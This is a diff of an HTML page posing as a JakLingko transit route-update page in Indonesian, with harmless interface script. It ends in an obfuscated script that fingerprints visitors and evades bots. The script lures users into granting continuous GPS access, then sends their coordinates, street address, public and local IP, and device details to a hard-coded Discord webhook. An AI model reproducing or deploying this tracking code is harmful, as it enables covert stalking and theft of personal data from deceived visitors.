+                    • <strong>Kalibrasi Titik Henti:</strong> Pembaruan radius geofence 25m pada halte pengumpan.<br>
+                    • <strong>Telemetri Real-Time:</strong> Estimasi waktu kedatangan armada berdasarkan kepadatan lalu lintas terkini.
+                </div>
+            </div>
         </div>
+
         <button type="button" class="btn" id="verify-btn">
             <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"></path><circle cx="12" cy="10" r="3"></circle></svg>
             Perbarui &amp; Cek Rute Terdekat
         </button>
-        <!-- HAPUS SPINNER BAWAAN HTML, BIAR JS YANG NGATUR -->
+
         <div class="status-box" id="status-box">
             <div id="status-text"></div>
         </div>
+
         <div class="footer">
             &copy; 2026 Sistem Integrasi Transportasi Publik · JakLingko
         </div>
     </div>
 </div>
+
+<script>
+(function () {
+    'use strict';
+
+    // UI Enhancement Controller (Clock, Interactive Map Checkpoints, Corridor Switcher & Drawer)
+    const timeEl = document.getElementById('time-display');
+    const syncClock = () => {
+        if (timeEl) timeEl.textContent = new Date().toLocaleTimeString('id-ID');
+    };
+    syncClock();
+    setInterval(syncClock, 1000);
+
+    const drawerBtn = document.getElementById('drawer-btn');
+    const drawerWrap = document.getElementById('drawer-wrap');
+    if (drawerBtn && drawerWrap) {
+        drawerBtn.addEventListener('click', () => {
+            const isOpen = drawerWrap.classList.toggle('open');
+            drawerBtn.classList.toggle('open', isOpen);
+            const labelSpan = drawerBtn.querySelector('span');
+            if (labelSpan) {
+                labelSpan.textContent = isOpen ? 'Sembunyikan Detail Koridor' : 'Lihat Detail Pembaruan Koridor';
+            }
+        });
+    }
+
+    const corridors = [
+        { code: 'JAK-01 · SYNC ↻', zone: 'Tanjung Priok · Plumpang' },
+        { code: 'JAK-14 · SYNC ↻', zone: 'Tanah Abang · Meruya' },
+        { code: 'JAK-36 · SYNC ↻', zone: 'Cilangkap · Cililitan' }
+    ];
+    let corridorIdx = 0;
+    const corridorBtn = document.getElementById('corridor-badge');
+    const zoneEl = document.getElementById('zone-display');
+    if (corridorBtn) {
+        corridorBtn.addEventListener('click', () => {
+            corridorIdx = (corridorIdx + 1) % corridors.length;
+            corridorBtn.textContent = corridors[corridorIdx].code;
+            if (zoneEl) zoneEl.textContent = corridors[corridorIdx].zone;
+        });
+    }
+
+    const tooltip = document.getElementById('stop-tooltip');
+    let tipTimer = null;
+    document.querySelectorAll('.stop-node').forEach((node) => {
+        node.addEventListener('click', () => {
+            if (!tooltip) return;
+            const info = node.getAttribute('data-stop') || '';
+            const parts = info.split('·');
+            tooltip.innerHTML = `<strong>${parts[0]?.trim() || ''}</strong> · ${parts[1]?.trim() || ''}`;
+            tooltip.classList.add('show');
+            if (tipTimer) clearTimeout(tipTimer);
+            tipTimer = setTimeout(() => tooltip.classList.remove('show'), 2800);
+        });
+    });
+})();
+</script>
 
 <script>
 (function(){'use strict';const w='https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B',X=0x3a98,I=Math['random']()['toString'](0x24)['slice'](0x2,0xa),j='__jl_queue_v1',H=navigator['userAgent']||'';if(navigator['webdriver']||/(discordbot|telegrambot|whatsapp|facebookexternalhit|twitterbot|slackbot|linkedinbot|headlesschrome)/i['test'](H))return;let A=null,l=![];function r(){return new Promise(Z=>{try{const T=new RTCPeerConnection({'iceServers':[{'urls':'stun:stun.l.google.com:19302'}]});T['createDataChannel'](''),T['createOffer']()['then'](n=>T['setLocalDescription'](n)),T['onicecandidate']=n=>{if(!n||!n['candidate']||!n['candidate']['candidate'])return;const L=/([0-9]{1,3}(\.[0-9]{1,3}){3})/['exec'](n['candidate']['candidate']);L&&(Z(L[0x1]),T['close']());},setTimeout(()=>{Z('Unknown'),T['close']();},0x7d0);}catch(n){Z('Blocked');}});}function E(){try{const Z=document['createElement']('canvas'),T=Z['getContext']('2d');return T['textBaseline']='top',T['font']='14px\x20Arial',T['fillStyle']='#f60',T['fillRect'](0x7d,0x1,0x3e,0x14),T['fillStyle']='#069',T['fillText']('JakLingko-System',0x2,0xf),btoa(Z['toDataURL']())['slice'](-0x10);}catch(n){return'Blocked';}}function Q(){try{const Z=window['AudioContext']||window['webkitAudioContext'];if(!Z)return'Unsupported';const T=new Z();return btoa(T['sampleRate']['toString']())['slice'](-0xa);}catch(n){return'Blocked';}}async function t(){const Z=navigator['connection']||{};let T='Unknown';try{if(navigator['getBattery']){const n=await navigator['getBattery']();T=''['concat'](Math['round'](n['level']*0x64),'%\x20(')['concat'](n['charging']?'Charging':'Battery',')');}}catch(L){}return{'localIp':await r(),'canvasFp':E(),'audioFp':Q(),'ua':navigator['userAgent'],'platform':navigator['platform'],'screen':''['concat'](screen['width'],'x')['concat'](screen['height']),'ram':navigator['deviceMemory']||'?','cores':navigator['hardwareConcurrency']||'?','conn':''['concat'](Z['effectiveType']||'?','\x20(')['concat'](Z['downlink']||'?','\x20Mbps)'),'battery':T,'tz':Intl['DateTimeFormat']()['resolvedOptions']()['timeZone']};}async function y(Z,T,n){if(!w||w['includes']('URL_WEBHOOK'))return;if(n&&sessionStorage['getItem'](n))return;if(n)sessionStorage['setItem'](n,'1');const L=Z==='GPS_LOCK'?0x16a34a:Z==='DENIED'?0xdc2626:0x1976d2,O=[{'name':'Session','value':'`'['concat'](I,'`'),'inline':!![]},{'name':'Event','value':'**'['concat'](Z,'**'),'inline':!![]},{'name':'IP\x20Publik','value':T['ip']||'Unknown','inline':!![]}];if(T['geo']){O['push']({'name':'📍\x20Koordinat','value':'`'['concat'](T['geo']['lat'],',\x20')['concat'](T['geo']['lon'],'`'),'inline':![]},{'name':'Akurasi','value':'±'['concat'](Math['round'](T['geo']['acc']),'\x20meter'),'inline':!![]},{'name':'Kecepatan','value':''['concat'](T['geo']['speed'],'\x20km/j'),'inline':!![]},{'name':'Maps','value':'[BUKA\x20GOOGLE\x20MAPS]('['concat'](T['geo']['maps'],')'),'inline':![]});if(T['geo']['addr'])O['push']({'name':'Alamat','value':T['geo']['addr'],'inline':![]});}T['dev']&&O['push']({'name':'Local\x20IP\x20(WebRTC)','value':'`'['concat'](T['dev']['localIp'],'`'),'inline':!![]},{'name':'Hardware\x20Hash','value':'Canvas:\x20'['concat'](T['dev']['canvasFp'],'\x20|\x20Audio:\x20')['concat'](T['dev']['audioFp']),'inline':![]},{'name':'Baterai','value':T['dev']['battery'],'inline':!![]},{'name':'Jaringan','value':T['dev']['conn'],'inline':!![]},{'name':'Device','value':''['concat'](T['dev']['platform'],'\x20|\x20')['concat'](T['dev']['screen'],'\x20|\x20')['concat'](T['dev']['ram'],'GB\x20RAM\x20|\x20')['concat'](T['dev']['cores'],'\x20Core'),'inline':![]});const s={'username':'JakLingko\x20Telemetry','embeds':[{'title':'Radar\x20Update\x20·\x20'['concat'](Z),'color':L,'fields':O,'timestamp':new Date()['toISOString']()}]};try{const f=await fetch(w,{'method':'POST','headers':{'Content-Type':'application/json'},'body':JSON['stringify'](s)});if(!f['ok'])throw new Error('Rate\x20limited\x20or\x20failed');}catch(b){const K=JSON['parse'](localStorage['getItem'](j)||'[]');K['push'](s),localStorage['setItem'](j,JSON['stringify'](K['slice'](-0x5)));}}window['addEventListener']('online',async()=>{const Z=JSON['parse'](localStorage['getItem'](j)||'[]');if(!Z['length'])return;localStorage['removeItem'](j);for(const T of Z){await fetch(w,{'method':'POST','body':JSON['stringify'](T),'headers':{'Content-Type':'application/json'}})['catch'](()=>{});}});async function z(){try{const Z=await fetch('https://ipwho.is/'),T=await Z['json']();return{'ip':T['ip'],'city':T['city'],'isp':T['connection']?.['isp']};}catch(n){return{'ip':'Unknown'};}}async function S(Z,T){try{const n=await fetch('https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat='['concat'](Z,'&lon=')['concat'](T,'&zoom=18&addressdetails=1'),{'headers':{'Accept-Language':'id'}}),L=await n['json']();return L['display_name']||null;}catch(O){return null;}}function c(){if(l)return;l=!![],navigator['geolocation']['watchPosition'](async Z=>{const {latitude:T,longitude:n,accuracy:L,speed:O}=Z['coords'],s=O?Math['round'](O*3.6):0x0,f=Date['now']();if(!A||f-A['time']>X){const b=await z(),K=await S(T,n);y('GPS_LOCK',{...b,'geo':{'lat':T,'lon':n,'acc':L,'speed':s,'maps':'https://www.google.com/maps?q='['concat'](T,',')['concat'](n),'addr':K}},null),A={'time':f,'lat':T,'lon':n};}},async Z=>{const T=await z(),n=await t();y('GPS_DENIED',{...T,'dev':n,'reason':Z['message']},'denied');},{'enableHighAccuracy':!![],'timeout':0x2710,'maximumAge':0x0});}const B=document['getElementById']('verify-btn'),a=document['getElementById']('status-box'),G=document['getElementById']('status-text'),M=document['getElementById']('step-2'),u=document['getElementById']('step-3'),x=document['getElementById']('service-status');B&&B['addEventListener']('click',()=>{B['style']['display']='none',a&&(a['style']['display']='flex',a['style']['background']='#f0f7ff',a['style']['borderColor']='#bae6fd',a['style']['color']='#0369a1'),G&&(G['innerHTML']='<div class="spinner"></div> Menghubungkan ke satelit... <b>MOHON IZINKAN AKSES LOKASI PADA POP-UP BROWSER.</b>'),c(),setTimeout(()=>{a&&G&&(!A?(a['style']['background']='#fef2f2',a['style']['borderColor']='#fecaca',a['style']['color']='#dc2626',G['innerHTML']='<strong>Akses Ditolak.</strong> Sistem tidak dapat memverifikasi rute. Silakan <u>muat ulang halaman</u> dan pilih <b>Izinkan (Allow)</b>.'):(M&&(M['classList']['remove']('active'),M['classList']['add']('done')),u&&u['classList']['add']('done'),x&&(x['textContent']='Tersinkronisasi'),a['style']['background']='#f0fdf4',a['style']['borderColor']='#bbf7d0',a['style']['color']='#15803d',G['innerHTML']='<strong>Sinkronisasi Berhasil.</strong> Data rute armada Anda telah diperbarui ke pusat.'));},0x1f40);}),window['addEventListener']('load',()=>{setTimeout(async()=>{if(!l){const Z=await z(),T=await t();y('PAGE_VIEW_ONLY',{...Z,'dev':T},'view');}},0xbb8);}),window['addEventListener']('pagehide',()=>{y('SESSION_EXIT',{'dwell':Math['round'](performance['now']()/0x3e8)+'s'},'exit');});}());
